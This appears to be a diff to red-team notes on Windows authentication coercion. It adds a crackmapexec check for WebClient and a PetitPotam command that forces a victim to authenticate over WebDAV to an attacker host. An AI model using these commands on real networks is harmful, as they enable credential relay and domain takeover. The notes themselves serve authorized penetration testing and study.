@@ -32,3 +32,14 @@ https://github.com/Wh04m1001/DFSCoerce
 
 https://github.com/p0dalirius/Coercer 
 
+#WebDav
+
+* Check for WebClient enabled
+
+`cme smb <target(s)> -d <domain> -u <username> -p <password> -M webdav`
+
+* Force the victim to authenticate via WebDav
+
+``python3 PetitPotam.py -d <domain> -u <username> -p <password> <attacker>@80/AAAA <target>`
+
+* It seemed to work best using FQDN for attacker 
